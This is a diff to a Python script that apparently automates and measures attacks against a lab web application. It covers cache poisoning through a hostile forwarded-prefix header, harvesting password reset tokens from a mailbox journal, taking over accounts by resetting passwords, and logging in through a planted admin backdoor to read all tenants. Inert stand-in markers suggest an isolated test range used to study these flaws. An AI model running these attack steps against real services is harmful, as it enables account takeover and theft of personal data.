@@ -366,6 +366,25 @@ def login_any(driver, base, user, timeout=25):
     return False
 
 
+def http_login(user, password, base=API):
+    """Scripted-client login with the app's antiforgery token (Login POST validates it)."""
+    cj = http.cookiejar.CookieJar()
+    op = urllib.request.build_opener(urllib.request.HTTPCookieProcessor(cj))
+    try:
+        _, page, _ = http_get(base + "/Account/Login", timeout=10)
+        m = re.search(r'name="__RequestVerificationToken"[^>]*value="([^"]+)"', page)
+        if not m:
+            return None, "no-token"
+        data = urllib.parse.urlencode({"username": user, "password": password,
+                                       "__RequestVerificationToken": m.group(1)}).encode()
+        r = op.open(urllib.request.Request(base + "/Account/Login", data=data,
+                                           headers={"Content-Type": "application/x-www-form-urlencoded"}),
+                    timeout=15)
+        return op, r.geturl()
+    except Exception as e:
+        return None, repr(e)[:200]
+
+
 def wait_exfil(user=None, ua=None, min_index=0, timeout=45):
     deadline = time.time() + timeout
     while time.time() < deadline:
@@ -611,9 +630,9 @@ def phase_variants_browser():
 def phase_carrier():
     log("PHASE", "carrier")
     # one-factor: the poisoning is a function of the request that populated the cache key.
-    clean = cache_fetch(EDGE_CACHE + "/onefactor?k=1")
+    clean = cache_fetch(EDGE_CACHE + "/news?k=1")
     log_json("CARRIER_CLEAN_POPULATE", clean)
-    hostile_on_clean = cache_fetch(EDGE_CACHE + "/onefactor?k=1",
+    hostile_on_clean = cache_fetch(EDGE_CACHE + "/news?k=1",
                                    {"X-Forwarded-Prefix": VARIANTS[0]["raw"]})
     log_json("CARRIER_HOSTILE_ON_CLEAN_ENTRY", hostile_on_clean)
     log("CACHE_ONEFACTOR_CLEAN", "yes" if not hostile_on_clean.get("hostile") else "no")
@@ -716,13 +735,19 @@ def phase_controls():
 def _takeover_from_journal(principal, exfil):
     """Complete the takeover the in-origin script started: read the reset token from the app's
     lab mailbox stand-in (journal) and reset the account, then authenticate from outside."""
-    text = wait_journal(r"RESET_TOKEN_ISSUED user=%s " % principal, timeout=20)
-    m = [ln for ln in text.splitlines() if "RESET_TOKEN_ISSUED user=%s " % principal in ln]
     out = {"user": principal, "exfil": bool(exfil)}
-    if not m:
+    token = None
+    deadline = time.time() + 30
+    while time.time() < deadline:
+        text = journal_text()
+        hits = re.findall(r"RESET_TOKEN_ISSUED user=%s mail_to=\S+ token=([0-9a-f]+)" % principal, text)
+        if hits:
+            token = hits[-1]
+            break
+        time.sleep(0.7)
+    if not token:
         out["reset"] = "no-token"
         return out
-    token = m[-1].split("token=")[-1].strip()
     try:
         s, body, _ = http_post_form(API + "/Account/ResetPassword",
                                     {"token": token, "newPassword": PRINCIPALS[principal]["new_password"]})
@@ -730,18 +755,14 @@ def _takeover_from_journal(principal, exfil):
     except Exception as e:
         out["reset"] = "error:%r" % (e,)
         return out
-    # Attacker session from a fresh client (no hostile header).
-    cj = http.cookiejar.CookieJar()
-    opener = urllib.request.build_opener(urllib.request.HTTPCookieProcessor(cj))
+    # Attacker session from a fresh client (no hostile header); the login POST is token-protected.
+    op, url = http_login(principal, PRINCIPALS[principal]["new_password"])
     try:
-        data = urllib.parse.urlencode({"username": principal,
-                                       "password": PRINCIPALS[principal]["new_password"]}).encode()
-        r = opener.open(urllib.request.Request(API + "/Account/Login", data=data,
-                                               headers={"Content-Type": "application/x-www-form-urlencoded"}),
-                        timeout=15)
-        out["login_status"] = r.status
-        out["login_url"] = r.geturl()
-        prof = opener.open(API + "/Portal/Profile", timeout=15).read().decode()
+        if op is None:
+            out["login_error"] = url
+            return out
+        out["login_url"] = url
+        prof = op.open(API + "/Portal/Profile", timeout=15).read().decode()
         out["profile_has_recovery"] = "attacker@inert.example" in prof
         out["profile_has_pii"] = "INERT-PII-" in prof
         out["takeover"] = "yes" if out.get("profile_has_pii") else "no"
@@ -888,14 +909,13 @@ def phase_fleet():
         log("ADMIN_CROSS_TENANT_LINES", p.get("adminTenantCount"))
         log("ADMIN_BACKDOOR_RESPONSE", (p.get("adminBackdoorResponse") or "")[:120])
     try:
-        cj = http.cookiejar.CookieJar()
-        op = urllib.request.build_opener(urllib.request.HTTPCookieProcessor(cj))
-        data = urllib.parse.urlencode({"username": BACKDOOR_USER, "password": BACKDOOR_PASSWORD}).encode()
-        r = op.open(urllib.request.Request(API + "/Account/Login", data=data,
-                                           headers={"Content-Type": "application/x-www-form-urlencoded"}),
-                    timeout=15)
-        op.open(API + "/Admin/AllTenants", timeout=15)
-        log("BACKDOOR_LOGIN", "ADMIN_BACKDOOR_LOGIN_MEASURED" if "/Portal" in r.geturl() else "no")
+        op, url = http_login(BACKDOOR_USER, BACKDOOR_PASSWORD)
+        if op is not None and "/Portal" in (url or ""):
+            tenants = op.open(API + "/Admin/AllTenants", timeout=15).read().decode()
+            log("BACKDOOR_TENANT_LINES", tenants.count("TENANT="))
+            log("BACKDOOR_LOGIN", "ADMIN_BACKDOOR_LOGIN_MEASURED")
+        else:
+            log("BACKDOOR_LOGIN", "no (%s)" % (url,))
     except Exception as e:
         log("BACKDOOR_LOGIN_ERROR", repr(e)[:200])
 
